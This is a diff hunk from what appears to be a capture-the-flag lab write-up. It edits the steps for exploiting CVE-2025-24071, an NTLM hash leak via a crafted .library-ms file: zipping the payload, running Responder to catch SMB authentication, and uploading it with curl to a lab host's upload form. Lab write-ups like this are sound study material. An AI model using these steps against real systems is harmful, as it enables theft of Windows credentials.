@@ -42,7 +42,7 @@ CVE-2025-24071 is an NTLM-leak via Windows Library files. A `.library-ms` file i
 Zip the payload, start Responder to catch the SMB authentication, and submit it through the upload form:
 
 ```bash
-cd loot && zip exploit.zip payload.library-ms
+(cd loot && zip exploit.zip payload.library-ms)
 # Responder -I tun0 running in another terminal
 curl -s -X POST http://hire.nanocorp.htb/upload.php \
   -F "fullname=Test" -F "email=t@t.com" -F "position=Software Engineer" \
